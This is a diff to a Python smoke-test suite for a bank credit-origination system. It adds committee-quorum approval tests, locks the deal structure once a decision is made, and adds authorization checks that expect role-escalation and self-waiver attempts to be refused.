@@ -24,6 +24,51 @@ def call(method, path, body=None, actor="test.user", expect=None):
         return e.code, (json.loads(txt) if txt else None)
 
 
+# ---- committee-aware decide (P0-3a) -------------------------------------------------------------
+# A CREDIT_COMMITTEE / BOARD_COMMITTEE route is a COMMITTEE: it is decided by a quorum of distinct
+# members, the router excluded (the engine's gate refuses the router's vote). A single-signatory tier
+# (RM_HEAD / CREDIT_OFFICER) keeps its one named decider. Members are cro first (then credit.committee
+# on a CREDIT_COMMITTEE tier); any further member is whichever seeded identity ACTOR_ROLE says holds
+# the rank at run time, with demo.user only as the last resort (owner decision (h)7 is open).
+_AUTH_RANK = {"RM_HEAD": 1, "CREDIT_OFFICER": 2, "CREDIT_COMMITTEE": 3, "CRO": 3, "BOARD_COMMITTEE": 4}
+_SEEDED_MEMBERS = ["cro", "credit.committee", "credit.officer.bot", "demo.user"]
+
+
+def committee_members(authority, router, quorum):
+    """`quorum` distinct seeded members holding `authority`'s rank, never the router."""
+    need = _AUTH_RANK.get(str(authority), 99)
+    st, recs = call("GET", "/config/api/masters/ACTOR_ROLE", actor="rm.user")
+    held = {}
+    if st == 200 and isinstance(recs, list):
+        held = {r.get("recordKey"): ((r.get("payload") or {}).get("roles") or [])
+                for r in recs if r.get("status", "ACTIVE") == "ACTIVE"}
+    order = ["cro"] + (["credit.committee"] if authority == "CREDIT_COMMITTEE" else []) + _SEEDED_MEMBERS
+    out = []
+    for a in order:
+        if a in out or a.lower() == str(router or "").lower():
+            continue
+        if held and not any(_AUTH_RANK.get(r, -1) >= need for r in held.get(a, [])):
+            continue
+        out.append(a)
+    return out[:max(2, int(quorum or 2))]
+
+
+def decide_routed(ref, body, single_actor):
+    """Decide a routed deal the way its routing requires: one named decider on a single-signatory
+    tier, else one vote from each of `quorumRequired` distinct eligible members until DECIDED.
+    Returns (status, last decision body) like call()."""
+    st, d = call("GET", f"/decision/api/decisions/{ref}", actor="rm.user")
+    if st != 200 or not isinstance(d, dict) or not d.get("committeeMode"):
+        return call("POST", f"/decision/api/decisions/{ref}/decide", body, actor=single_actor)
+    out = d
+    for m in committee_members(d.get("requiredAuthority"), d.get("routedBy"), d.get("quorumRequired")):
+        st, out = call("POST", f"/decision/api/decisions/{ref}/decide", body, actor=m)
+        if st != 200 or (isinstance(out, dict) and out.get("status") == "DECIDED"):
+            break
+    return st, out
+
+
+
 def check(name, cond, detail=""):
     global PASS, FAIL
     if cond:
@@ -32,6 +77,18 @@ def check(name, cond, detail=""):
     else:
         FAIL += 1
         print(f"  FAIL  {name}  {detail}")
+
+
+def assert_status_never_typed():
+    """P0-1e: this suite never TYPES the application status — past PRICING it is derived from the decision of
+    record. A status PATCH reintroduced here would be a refused or same-value write that hides whether the
+    lifecycle derived the status, so the suite's own source is checked for one."""
+    import re as _re_p
+    with open(__file__, encoding="utf-8") as fh:
+        src = fh.read()
+    hits = _re_p.findall(r'"PATCH",\s*f"/origination/api/applications/\{[^}]+\}/status"', src)
+    check("P0-1e: the suite sends no application-status PATCH (the status is derived, never typed)",
+          not hits, f"{len(hits)} status PATCH call(s) in {__file__}")
 
 
 def fill_min_profile(cp_id, actor):
@@ -186,7 +243,7 @@ check("EBITDA derived in latest period",
 st, _ = call("POST", f"/risk/api/risk/{ref}/rate", actor="analyst.user")
 check("rating blocked before spread confirm", st == 409, f"{st}")
 
-st, app = call("POST", f"/origination/api/applications/{ref}/spread/confirm", actor="analyst.user")
+st, app = call("POST", f"/origination/api/applications/{ref}/spread/confirm", actor="credit.officer")
 check("spread confirmed", st == 200 and app["spreadConfirmed"], f"{st}")
 
 print("== 5. Rating ==")
@@ -241,19 +298,129 @@ st, pricing = call("POST", f"/risk/api/risk/{ref}/pricing", actor="rm.user")
 check("pricing produced", st == 200, f"{st} {pricing}")
 check("recommended rate above cost of funds", pricing["recommendedRate"] > 0.075, str(pricing.get("recommendedRate")))
 
+# STRUCTURE BEFORE ROUTING. The facility / collateral / sublimit structure is built while the deal is
+# still structuring — capital and pricing above are computed before it, exactly as they always were —
+# and it is what the DoA matrix routes on (the deal total, §8). It used to be added in §16, AFTER the
+# committee's CONDITIONAL_APPROVE: the very hole that let a sanction bind less than what got booked.
+# Once a credit decision is routed or decided the structure is LOCKED, which §16 now asserts.
+print("== 7b. Facilities · collaterals · envelope (built BEFORE routing) ==")
+st, fac = call("POST", f"/origination/api/applications/{ref}/facilities",
+               {"facilityType": "WORKING_CAPITAL", "amount": 150_000_000, "currency": "INR",
+                "tenorMonths": 12, "purpose": "Working capital line", "indicativeRate": 0.105}, actor="rm.user")
+check("additional facility added", st == 200 and not fac["primary"], f"{st}")
+st, facs = call("GET", f"/origination/api/applications/{ref}/facilities")
+check("primary + additional facility listed", st == 200 and len(facs) >= 2, f"{st} {len(facs) if facs else 0}")
+st, col = call("POST", f"/origination/api/applications/{ref}/collaterals",
+               {"collateralType": "RECEIVABLES", "description": "Trade receivables pool",
+                "marketValue": 200_000_000, "haircut": 0.5, "perfectionStatus": "IN_PROGRESS"}, actor="analyst.user")
+check("additional collateral added", st == 200, f"{st}")
+st, env = call("GET", f"/origination/api/applications/{ref}/envelope")
+check("deal envelope returns multi-facility/multi-collateral", st == 200 and len(env["facilities"]) >= 2 and len(env["collaterals"]) >= 2, f"{st}")
+
+print("== 7c. Sublimits and interchangeability ==")
+# Use the WC facility we added to build a CC/LC/BG sublimit set, with CC+LC interchangeable.
+wc = next((f for f in facs if f["facilityType"] == "WORKING_CAPITAL"), facs[-1])
+def add_sublimit(code, ptype, amount, group=None):
+    return call("POST", f"/origination/api/applications/facilities/{wc['id']}/sublimits",
+                {"code": code, "productType": ptype, "amount": amount, "currency": wc["currency"],
+                 "tenorMonths": 12, "purpose": code, "interchangeableGroup": group}, actor="analyst.user")
+st, s1 = add_sublimit("CC", "CASH_CREDIT", 60_000_000, "WC_FUNDED")
+st2, s2 = add_sublimit("BD", "BILL_DISCOUNTING", 40_000_000, "WC_FUNDED")
+st3, s3 = add_sublimit("BG", "BANK_GUARANTEE", 50_000_000, None)   # hard cap, not fungible
+check("CC + BD + BG sublimits added under WC", st == 200 and st2 == 200 and st3 == 200, f"{st}/{st2}/{st3}")
+# Negative: a sublimit that would overflow the facility cap must be rejected.
+st_over, _ = add_sublimit("EXTRA", "OVERDRAFT", 999_000_000, None)
+check("sublimit exceeding facility cap rejected (400)", st_over == 400, f"{st_over}")
+# Verify enriched facility view exposes sublimits + the WC_FUNDED interchangeability pool.
+st, fv = call("GET", f"/origination/api/applications/{ref}/facilities/view")
+check("facility view returned", st == 200, f"{st}")
+wc_view = next((f for f in fv if f["id"] == wc["id"]), {})
+check("WC facility view has 3 sublimits", len(wc_view.get("sublimits", [])) == 3,
+      str(len(wc_view.get("sublimits", []))))
+# Interchangeable-group combined cap is the SHARED cap (max member amount), NOT the sum of members
+# (members of a fungible pool share one cap; summing double-counts the same headroom). CC 60m + BD 40m
+# => shared cap 60m. (Runtime pooled-headroom enforcement in limit-service is unchanged.)
+check("WC_FUNDED group has 2 members and shared cap 60m (max member, not the 100m sum)",
+      any(g["groupKey"] == "WC_FUNDED" and g["memberCount"] == 2 and abs(g["combinedCap"] - 60_000_000) < 1
+          for g in wc_view.get("interchangeabilityGroups", [])),
+      str(wc_view.get("interchangeabilityGroups")))
+check("BG sublimit is non-fungible (hard cap)",
+      any(s["code"] == "BG" and not s["fungible"] for s in wc_view.get("sublimits", [])))
+
 print("== 8. Approval workflow (DoA) ==")
 st, cov = call("POST", f"/decision/api/decisions/{ref}/covenants", {
     "covenantType": "FINANCIAL_MAINTENANCE", "metric": "DSCR", "operator": ">=", "threshold": 1.25,
     "testFrequency": "QUARTERLY", "source": "borrower_management_accounts", "curePeriodDays": 30,
     "breachSeverity": "MAJOR", "onBreach": ["notify_RM", "raise_EWS", "trigger_review"]}, actor="analyst.user")
 check("covenant added", st == 200, f"{st}")
+
+
+def _figures_of_record(r):
+    """The authoritative figures a decision must never move (GET /risk/api/risk/{ref})."""
+    st, v = call("GET", f"/risk/api/risk/{r}")
+    rt, pr = (v or {}).get("rating") or {}, (v or {}).get("pricing") or {}
+    return st, (bool(rt) and bool(pr)), (rt.get("finalGrade"), rt.get("pd"), rt.get("lgd"),
+                                          pr.get("recommendedRate"), pr.get("raroc"))
+
+
+def _longest_number(text):
+    import re as _r
+    return max((len(m) for m in _r.findall(r"\d+", text or "")), default=0)
+
+
+_fst, _fok, figures_before_route = _figures_of_record(ref)
+check("non-vacuity: the figures of record are readable (200, rating + pricing present) before routing",
+      _fst == 200 and _fok, f"{_fst} {figures_before_route}")
+
 st, dec = call("POST", f"/decision/api/decisions/{ref}/route", actor="credit.ops")
 check("routed for approval", st == 200, f"{st} {dec}")
 required = dec["requiredAuthority"]
+# (i)#17 REAL QUEUE ITEMS: a routed decision is real work on approval.queue (it used to create no WorkItem,
+# so My Workspace showed an empty approval inbox beside pending decisions).
+st, _dtasks = call("GET", f"/workflow/api/tasks/subject?type=CreditDecision&ref={ref}")
+_dq = [t for t in (_dtasks or []) if t.get("taskType") == "CREDIT_DECISION_APPROVAL"
+       and t.get("dedupeKey") == f"DEC:{dec.get('id')}"]
+check("(i)#17: routing created ONE CREDIT_DECISION_APPROVAL item on approval.queue for this decision, open",
+      st == 200 and len(_dq) == 1 and _dq[0].get("queueKey") == "approval.queue"
+      and _dq[0].get("status") not in ("COMPLETED", "WITHDRAWN", "CANCELLED")
+      and (_dq[0].get("payload") or {}).get("requiredAuthority") == required,
+      f"{st} {_dtasks}")
 check("required authority resolved", required in ("RM_HEAD", "CREDIT_OFFICER", "CREDIT_COMMITTEE", "BOARD_COMMITTEE"), required)
 # Stage-4 committee ladder: the routed decision now names its committee tier + composition (additive).
 check("routed decision names its Stage-4 committee tier", bool(dec.get("committeeLabel")), dec.get("committeeLabel"))
 check("routed decision carries committee composition", bool(dec.get("committeeComposition")), dec.get("committeeComposition"))
+# Routing evidence (V99.1): the basis, the pack and the rule the matrix was evaluated under.
+# The structure built in §7b (800M term loan + 150M working capital) is what gets routed: the deal
+# TOTAL — every main-line facility counted at its CURRENT amount (the facility of record, not the
+# never-updated requestedAmount), converted into the matrix currency (INR for IN-RBI).
+_rb = dec.get("routingBasis") or {}
+_rlines = _rb.get("facilities") or []
+check("a two-facility deal routes on its DEAL TOTAL (800M + 150M = 950M, SUM_OF_MAIN_LINE_FACILITIES)",
+      dec.get("amount") == 800_000_000 and dec.get("routedExposure") == 950_000_000
+      and _rb.get("basis") == "SUM_OF_MAIN_LINE_FACILITIES",
+      str((dec.get("routedExposure"), dec.get("amount"), _rb.get("basis"))))
+check("every facility of record is counted in the routing evidence, in the matrix currency (INR)",
+      _rb.get("currency") == "INR" and len(_rlines) == 2
+      and all(l.get("counted") is True for l in _rlines)
+      and sum(l.get("convertedAmount") or 0 for l in _rlines) == 950_000_000,
+      str((_rb.get("currency"), _rlines)))
+ROUTED_EXPOSURE = dec.get("routedExposure")
+check("the routing evidence names the DOA_MATRIX pack + version and the rule applied",
+      bool(dec.get("doaPackCode")) and isinstance(dec.get("doaPackVersion"), int) and bool(dec.get("ruleApplied")),
+      str((dec.get("doaPackCode"), dec.get("doaPackVersion"), dec.get("ruleApplied"))))
+check("the rule text quotes no sentinel ceiling (no number longer than 20 digits)",
+      _longest_number(dec.get("ruleApplied")) <= 20, str(dec.get("ruleApplied")))
+
+# ---- DIRECTION 1: a committee-class authority is decided by a COMMITTEE (P0-3a) ----
+# 950M is above the CREDIT_OFFICER band, so this routes CREDIT_COMMITTEE or (escalated) BOARD_COMMITTEE.
+# Neither seeded level declares `committee`, yet both are committee authorities: the invariant forces
+# committee mode with a quorum of at least two distinct members, the router excluded.
+check("a 950M deal routes to a committee-class authority", required in ("CREDIT_COMMITTEE", "BOARD_COMMITTEE"),
+      required)
+check("committee-class authority => committee mode, quorum >= 2, decisionMode COMMITTEE",
+      dec.get("committeeMode") is True and dec.get("quorumRequired", 0) >= 2
+      and dec.get("decisionMode") == "COMMITTEE" and dec.get("approvalGateStageKey") == "APPROVAL",
+      str({k: dec.get(k) for k in ("committeeMode", "quorumRequired", "decisionMode", "approvalGateStageKey")}))
 
 # negative (G1): authority is resolved from ACTOR_ROLE, never the request body. An
 # analyst self-attesting BOARD_COMMITTEE in the body is STILL blocked.
@@ -263,22 +430,101 @@ st, _ = call("POST", f"/decision/api/decisions/{ref}/decide",
 check("self-attested BOARD_COMMITTEE ignored — analyst still 403", st == 403, f"{st}")
 
 # a genuine CREDIT_OFFICER (rank 2) is blocked when the deal routes above their rank
-if required in ("CREDIT_COMMITTEE", "BOARD_COMMITTEE"):
-    st, _ = call("POST", f"/decision/api/decisions/{ref}/decide",
-                 {"outcome": "APPROVE", "role": required, "rationale": "x"}, actor="credit.officer")
-    check("genuine CREDIT_OFFICER blocked when routing exceeds rank (403)", st == 403, f"{st}")
+st, _ = call("POST", f"/decision/api/decisions/{ref}/decide",
+             {"outcome": "APPROVE", "role": required, "rationale": "x"}, actor="credit.officer")
+check("genuine CREDIT_OFFICER blocked when routing exceeds rank (403)", st == 403, f"{st}")
 
-# an actor who TRULY holds the routed authority succeeds (cro holds CREDIT_COMMITTEE + BOARD_COMMITTEE)
-st, dec = call("POST", f"/decision/api/decisions/{ref}/decide",
-               {"outcome": "CONDITIONAL_APPROVE", "role": required,
-                "rationale": "Strong coverage; standard conditions.",
-                "conditions": ["Maintain DSCR >= 1.25x", "Charge over plant & machinery"]}, actor="cro")
-check("decision recorded by an actor who truly holds the authority", st == 200 and dec["status"] == "DECIDED", f"{st} {dec}")
+# One member who TRULY holds the routed authority is NOT enough: their vote leaves the decision pending.
+cmte_vote = {"outcome": "CONDITIONAL_APPROVE", "role": required,
+             "rationale": "Strong coverage; standard conditions.",
+             "conditions": ["Maintain DSCR >= 1.25x", "Charge over plant & machinery"]}
+members = committee_members(required, "credit.ops", dec.get("quorumRequired"))
+check("two distinct eligible members resolved (router excluded)",
+      len(members) >= 2 and "credit.ops" not in members, str(members))
+st, v1 = call("POST", f"/decision/api/decisions/{ref}/decide", cmte_vote, actor=members[0])
+check(f"one member's vote ({members[0]}) leaves the committee decision PENDING_APPROVAL",
+      st == 200 and v1.get("status") == "PENDING_APPROVAL" and v1.get("outcome") is None, f"{st} {v1}")
+st, dec = call("POST", f"/decision/api/decisions/{ref}/decide", cmte_vote, actor=members[1])
+check(f"a second distinct member ({members[1]}) meets quorum -> DECIDED by COMMITTEE",
+      st == 200 and dec.get("status") == "DECIDED" and dec.get("decidedBy") == "COMMITTEE"
+      and dec.get("outcome") == "CONDITIONAL_APPROVE", f"{st} {dec}")
 check("deciderRole is a resolved role, not the body claim",
       dec.get("deciderRole") in ("CREDIT_COMMITTEE", "BOARD_COMMITTEE", "CRO"), dec.get("deciderRole"))
+st, _trail = call("GET", f"/decision/api/audit/subject?type=Application&id={ref}")
+_recd = [e for e in (_trail or []) if e.get("eventType") == "DECISION_RECORDED"]
+_named = [m.get("approver") for m in ((_recd[-1].get("detail") or {}).get("approvingMembers") or [])] if _recd else []
+check("the committee's DECISION_RECORDED is SYSTEM ('COMMITTEE' is not a human) and names both members",
+      bool(_recd) and _recd[-1].get("actorType") == "SYSTEM" and sorted(_named) == sorted(members[:2]),
+      str([(e.get("actor"), e.get("actorType")) for e in _recd]) + f" named={_named}")
+_fst, _fok, figures_after_decision = _figures_of_record(ref)
+check("INVARIANT: grade / PD / LGD / recommended rate / RAROC byte-identical across routing + committee",
+      _fst == 200 and _fok and figures_after_decision == figures_before_route,
+      f"{figures_before_route} -> {figures_after_decision}")
+
+# ---- DIRECTION 2: an individual tier is still ONE signatory (quorum 1, no gate) ----
+st, _cp2 = call("POST", "/counterparty/api/counterparties", {
+    "legalName": "Smoke Single Signatory Ltd", "legalForm": "PUBLIC_LTD", "registrationNo": "SMK-SINGLE-SIG",
+    "jurisdiction": "IN-RBI", "segment": "MID_CORPORATE", "sector": "MANUFACTURING", "country": "IN",
+    "listedEntity": True, "regulatedFi": False, "pep": False, "adverseMedia": False,
+    "highRiskJurisdiction": False, "complexOwnership": False}, actor="rm.user")
+st, _app2 = call("POST", "/origination/api/applications", {
+    "counterpartyId": _cp2["id"], "counterpartyRef": _cp2["reference"], "counterpartyName": _cp2["legalName"],
+    "jurisdiction": "IN-RBI", "segment": "MID_CORPORATE", "facilityType": "TERM_LOAN",
+    "requestedAmount": 40_000_000, "currency": "INR", "tenorMonths": 36, "purpose": "Single-signatory control",
+    "collateralType": "PROPERTY", "collateralValue": 60_000_000, "secured": True}, actor="rm.user")
+sref = _app2["reference"]
+call("POST", f"/origination/api/applications/{sref}/spread", {"periods": [
+    period("FY2024", "IND_AS", 5e9, 3.2e9, 0.9e9, 0.2e9, 0.15e9, 0.12e9, 6e9, 2.5e9, 0.6e9, 1.5e9, 0.5e9, 1.2e9, 0.2e9, 2.8e9, 0.7e9),
+    period("FY2023", "IND_AS", 4.5e9, 2.95e9, 0.85e9, 0.18e9, 0.16e9, 0.10e9, 5.6e9, 2.3e9, 0.5e9, 1.45e9, 0.55e9, 1.25e9, 0.2e9, 2.5e9, 0.6e9)]},
+    actor="analyst.user")
+call("POST", f"/origination/api/applications/{sref}/spread/confirm", actor="credit.officer")
+call("POST", f"/risk/api/risk/{sref}/rate", actor="analyst.user")
+call("POST", f"/risk/api/risk/{sref}/rating/confirm", actor="credit.officer")
+st, sdec = call("POST", f"/decision/api/decisions/{sref}/route", actor="credit.ops")
+check("a 40M deal routes to an INDIVIDUAL tier (RM_HEAD / CREDIT_OFFICER)",
+      st == 200 and sdec.get("requiredAuthority") in ("RM_HEAD", "CREDIT_OFFICER"), f"{st} {sdec}")
+# (The main deal now routes on its two-facility total, so the single-facility basis is pinned here.)
+# Since the refute round a single facility is counted at its CURRENT amount (the facility of record, not
+# the never-updated requestedAmount); on an unamended deal the two coincide, so 40M still routes.
+_srb = sdec.get("routingBasis") or {}
+_sl = _srb.get("facilities") or []
+check("a single-facility deal routes on its one facility of record, counted (SUM_OF_MAIN_LINE_FACILITIES)",
+      sdec.get("routedExposure") == sdec.get("amount") == 40_000_000
+      and _srb.get("basis") == "SUM_OF_MAIN_LINE_FACILITIES"
+      and len(_sl) == 1 and _sl[0].get("counted") is True,
+      str((sdec.get("routedExposure"), sdec.get("amount"), _srb.get("basis"), _sl)))
+check("an individual tier stays single-signatory: committeeMode false, quorum 1, no gate",
+      sdec.get("committeeMode") is False and sdec.get("quorumRequired") == 1
+      and sdec.get("decisionMode") == "SINGLE_SIGNATORY" and sdec.get("approvalGateStageKey") is None,
+      str({k: sdec.get(k) for k in ("committeeMode", "quorumRequired", "decisionMode", "approvalGateStageKey")}))
+st, sfin = call("POST", f"/decision/api/decisions/{sref}/decide",
+                {"outcome": "APPROVE", "role": sdec.get("requiredAuthority"), "rationale": "Within delegation."},
+                actor="credit.officer")
+check("ONE named signatory decides the individual tier (DECIDED, decidedBy the human)",
+      st == 200 and sfin.get("status") == "DECIDED" and sfin.get("decidedBy") == "credit.officer", f"{st} {sfin}")
 
 print("== 9-12. Portfolio: book, ECL, EWS, concentration, stress ==")
-call("PATCH", f"/origination/api/applications/{ref}/status", {"status": "APPROVED"}, actor="credit.ops")
+# The application status past PRICING is DERIVED from the decision of record (LIFECYCLE-PLAN §3); nothing
+# types it. Where this suite used to PATCH it to APPROVED (a refused or same-value no-op since the lifecycle
+# round, P0-1e), it now asserts the derived truth origination itself states: the status the decision gives,
+# on a LIFECYCLE basis naming THIS decision, in sync with the evidence.
+
+
+def lifecycle_truth(r, expected, decision_id, label):
+    st, lv = call("GET", f"/origination/api/applications/{r}/lifecycle", actor="rm.user")
+    lv = lv if isinstance(lv, dict) else {}
+    check(f"lifecycle: {label} reads {expected}, DERIVED (statusBasis LIFECYCLE, inSync) from decision #{decision_id}",
+          st == 200 and lv.get("status") == expected and lv.get("derivedStatus") == expected
+          and lv.get("statusBasis") == "LIFECYCLE" and lv.get("inSync") is True
+          and decision_id is not None and lv.get("statusDecisionId") == decision_id,
+          f"{st} " + str({k: lv.get(k) for k in ("status", "derivedStatus", "statusBasis", "inSync",
+                                                 "statusDecisionId", "derivation", "derivationReason")}))
+
+
+lifecycle_truth(ref, "CONDITIONALLY_APPROVED", dec.get("id"), "the committee's CONDITIONAL_APPROVE deal")
+lifecycle_truth(sref, "APPROVED", sfin.get("id") if isinstance(sfin, dict) else None,
+                "the single signatory's APPROVE deal")
+assert_status_never_typed()
 st, exp = call("POST", f"/portfolio/api/portfolio/exposures/{ref}/register", {"daysPastDue": 0}, actor="credit.ops")
 check("exposure booked", st == 200, f"{st} {exp}")
 st, ecl = call("POST", f"/portfolio/api/portfolio/exposures/{ref}/ecl", actor="credit.ops")
@@ -325,49 +571,33 @@ check("core-banking re-ingest idempotent", st == 200 and r2["duplicate"], f"{st}
 st, ecl2 = call("GET", f"/portfolio/api/portfolio/exposures/{ref}/ecl/latest")
 check("ECL latest readable (GET)", st == 200 and ecl2["stage"].startswith("STAGE"), f"{st}")
 
-print("== 16. Facilities · collaterals · envelope ==")
-st, fac = call("POST", f"/origination/api/applications/{ref}/facilities",
-               {"facilityType": "WORKING_CAPITAL", "amount": 150_000_000, "currency": "INR",
-                "tenorMonths": 12, "purpose": "Working capital line", "indicativeRate": 0.105}, actor="rm.user")
-check("additional facility added", st == 200 and not fac["primary"], f"{st}")
-st, facs = call("GET", f"/origination/api/applications/{ref}/facilities")
-check("primary + additional facility listed", st == 200 and len(facs) >= 2, f"{st} {len(facs) if facs else 0}")
-st, col = call("POST", f"/origination/api/applications/{ref}/collaterals",
-               {"collateralType": "RECEIVABLES", "description": "Trade receivables pool",
-                "marketValue": 200_000_000, "haircut": 0.5, "perfectionStatus": "IN_PROGRESS"}, actor="analyst.user")
-check("additional collateral added", st == 200, f"{st}")
-st, env = call("GET", f"/origination/api/applications/{ref}/envelope")
-check("deal envelope returns multi-facility/multi-collateral", st == 200 and len(env["facilities"]) >= 2 and len(env["collaterals"]) >= 2, f"{st}")
-
-print("== 16b. Sublimits and interchangeability ==")
-# Use the WC facility we added to build a CC/LC/BG sublimit set, with CC+LC interchangeable.
-wc = next((f for f in facs if f["facilityType"] == "WORKING_CAPITAL"), facs[-1])
-def add_sublimit(code, ptype, amount, group=None):
-    return call("POST", f"/origination/api/applications/facilities/{wc['id']}/sublimits",
-                {"code": code, "productType": ptype, "amount": amount, "currency": wc["currency"],
-                 "tenorMonths": 12, "purpose": code, "interchangeableGroup": group}, actor="analyst.user")
-st, s1 = add_sublimit("CC", "CASH_CREDIT", 60_000_000, "WC_FUNDED")
-st2, s2 = add_sublimit("BD", "BILL_DISCOUNTING", 40_000_000, "WC_FUNDED")
-st3, s3 = add_sublimit("BG", "BANK_GUARANTEE", 50_000_000, None)   # hard cap, not fungible
-check("CC + BD + BG sublimits added under WC", st == 200 and st2 == 200 and st3 == 200, f"{st}/{st2}/{st3}")
-# Negative: a sublimit that would overflow the facility cap must be rejected.
-st_over, _ = add_sublimit("EXTRA", "OVERDRAFT", 999_000_000, None)
-check("sublimit exceeding facility cap rejected (400)", st_over == 400, f"{st_over}")
-# Verify enriched facility view exposes sublimits + the WC_FUNDED interchangeability pool.
-st, fv = call("GET", f"/origination/api/applications/{ref}/facilities/view")
-check("facility view returned", st == 200, f"{st}")
-wc_view = next((f for f in fv if f["id"] == wc["id"]), {})
-check("WC facility view has 3 sublimits", len(wc_view.get("sublimits", [])) == 3,
-      str(len(wc_view.get("sublimits", []))))
-# Interchangeable-group combined cap is the SHARED cap (max member amount), NOT the sum of members
-# (members of a fungible pool share one cap; summing double-counts the same headroom). CC 60m + BD 40m
-# => shared cap 60m. (Runtime pooled-headroom enforcement in limit-service is unchanged.)
-check("WC_FUNDED group has 2 members and shared cap 60m (max member, not the 100m sum)",
-      any(g["groupKey"] == "WC_FUNDED" and g["memberCount"] == 2 and abs(g["combinedCap"] - 60_000_000) < 1
-          for g in wc_view.get("interchangeabilityGroups", [])),
-      str(wc_view.get("interchangeabilityGroups")))
-check("BG sublimit is non-fungible (hard cap)",
-      any(s["code"] == "BG" and not s["fungible"] for s in wc_view.get("sublimits", [])))
+print("== 16. Structure of record is LOCKED by the credit decision ==")
+# The committee DECIDED the deal on the structure built in §7b (§9 asserts the status it derives: CONDITIONALLY_APPROVED).
+# Every structure write is now refused 409 — the ADD paths too, which used to have no gate at all (a
+# facility or a collateral could be added to a decided deal, and a sublimit add was "permissive at any
+# status") — and the envelope, whose total IS the routed exposure, stays byte-identical.
+st, env_locked = call("GET", f"/origination/api/applications/{ref}/envelope")
+check("non-vacuity: the decided envelope's total is the decision's routed exposure (950M)",
+      st == 200 and abs(env_locked.get("totalProposedAmount", 0) - 950_000_000) < 1
+      and abs(env_locked.get("totalProposedAmount", 0) - (ROUTED_EXPOSURE or 0)) < 1,
+      f"{st} total={(env_locked or {}).get('totalProposedAmount')} routed={ROUTED_EXPOSURE}")
+st, r = call("POST", f"/origination/api/applications/{ref}/facilities",
+             {"facilityType": "WORKING_CAPITAL", "amount": 900_000_000, "currency": "INR",
+              "tenorMonths": 12, "purpose": "added after the decision", "indicativeRate": 0.105}, actor="rm.user")
+check("adding a facility to the DECIDED deal is refused (409)", st == 409, f"{st} {r}")
+st, r = call("PATCH", f"/origination/api/applications/facilities/{wc['id']}", {"amount": 800_000_000},
+             actor="rm.user")
+check("raising a facility amount on the DECIDED deal is refused (409)", st == 409, f"{st} {r}")
+st, r = call("POST", f"/origination/api/applications/{ref}/collaterals",
+             {"collateralType": "RECEIVABLES", "description": "added after the decision",
+              "marketValue": 50_000_000, "haircut": 0.5, "perfectionStatus": "IN_PROGRESS"}, actor="analyst.user")
+check("adding a collateral to the DECIDED deal is refused (409)", st == 409, f"{st} {r}")
+st, r = add_sublimit("LATE", "OVERDRAFT", 10_000_000, None)
+check("adding a sublimit to the DECIDED deal is refused (409)", st == 409, f"{st} {r}")
+st, env_after_lock = call("GET", f"/origination/api/applications/{ref}/envelope")
+check("INVARIANT: the decided envelope is byte-identical after the refused structure writes",
+      st == 200 and json.dumps(env_after_lock, sort_keys=True) == json.dumps(env_locked, sort_keys=True),
+      f"{(env_locked or {}).get('totalProposedAmount')} -> {(env_after_lock or {}).get('totalProposedAmount')}")
 
 print("== 17. Covenant testing history ==")
 st, tests = call("POST", f"/decision/api/decisions/{ref}/covenants/test", actor="analyst.user")
@@ -650,6 +880,26 @@ st, cad = call("POST", "/decision/api/cad/cases",
 items = cad["items"] if cad else []
 check("CAD case opened with checklist from master", st == 200 and len(items) >= 3, f"{st} {len(items)}")
 case_id = cad["cadCase"]["id"]
+st, _ctasks = call("GET", f"/workflow/api/tasks/subject?type=CadCase&ref={ref}")
+_cq = [t for t in (_ctasks or []) if t.get("taskType") == "CAD_DOCUMENTATION" and t.get("dedupeKey") == f"CAD:{case_id}"]
+check("(i)#17: opening the CAD case created ONE CAD_DOCUMENTATION item on cad.queue, open",
+      st == 200 and len(_cq) == 1 and _cq[0].get("queueKey") == "cad.queue"
+      and _cq[0].get("status") not in ("COMPLETED", "WITHDRAWN", "CANCELLED"), f"{st} {_ctasks}")
+# 5.9-b: a direct item update may never WAIVE — a waiver is the two-level deviation flow's outcome. This
+# used to be a 200 from ANY named actor, which waived a mandatory document in one call.
+st, selfwaive = call("POST", f"/decision/api/cad/items/{items[0]['id']}", {"status": "WAIVED", "docRef": "-"},
+                     actor="cad.officer")
+check("5.9-b: a direct update to WAIVED is refused 403 (waivers go through the 2-level deviation flow)",
+      st == 403 and "deviation" in json.dumps(selfwaive or {}).lower(), f"{st} {selfwaive}")
+st, recut = call("GET", f"/decision/api/cad/cases/{case_id}")
+check("5.9-b: the refused waiver left the item PENDING",
+      st == 200 and next(i for i in recut["items"] if i["id"] == items[0]["id"])["status"] == "PENDING",
+      f"{st} {recut and [i['status'] for i in recut.get('items', [])]}")
+# CAD_ITEM_UPDATE: an actor the directory recognises only as a front-line RM is not the CAD maker lane.
+st, rmcomply = call("POST", f"/decision/api/cad/items/{items[0]['id']}", {"status": "COMPLIED", "docRef": "DMS-1"},
+                    actor="rm.user")
+check("5.9-b: an RM-only actor cannot comply a CAD item (403 naming cad-item-update)",
+      st == 403 and "cad-item-update" in json.dumps(rmcomply or {}), f"{st} {rmcomply}")
 # comply all but the last item; the last goes to deviation/waiver
 for it in items[:-1]:
     call("POST", f"/decision/api/cad/items/{it['id']}", {"status": "COMPLIED", "docRef": "DMS-1"}, actor="cad.officer")
@@ -667,15 +917,34 @@ st, samel = call("POST", f"/decision/api/cad/deviations/{dev['id']}/decision", {
 check("L2 must differ from L1 (403)", st == 403, f"{st}")
 st, l2 = call("POST", f"/decision/api/cad/deviations/{dev['id']}/decision", {"approve": True, "comment": "ok L2"}, actor="cad.l2")
 check("L2 approves -> deviation approved (item waived)", st == 200 and l2["status"] == "APPROVED", f"{st}")
-# complete + limit release
-st, comp = call("POST", f"/decision/api/cad/cases/{case_id}/complete", actor="cad.officer")
+st, reopen = call("POST", f"/decision/api/cad/items/{last['id']}", {"status": "PENDING"}, actor="cad.officer")
+check("5.9-b: a two-level waiver cannot be overwritten by a direct item update (409)", st == 409, f"{st} {reopen}")
+# complete + limit release — the CAD CHECKER's acts: a CAD_OPS holder (cad.maker) who complied no item.
+st, notrole = call("POST", f"/decision/api/cad/cases/{case_id}/complete", actor="cad.officer")
+check("completion needs a CAD checker role — cad.officer (no CAD_OPS) is 403", st == 403, f"{st} {notrole}")
+st, comp = call("POST", f"/decision/api/cad/cases/{case_id}/complete", actor="cad.maker")
 check("CAD checklist completed (all complied/waived)", st == 200 and comp["cadCase"]["status"] == "COMPLETED", f"{st}")
+st, _ctasks2 = call("GET", f"/workflow/api/tasks/subject?type=CadCase&ref={ref}")
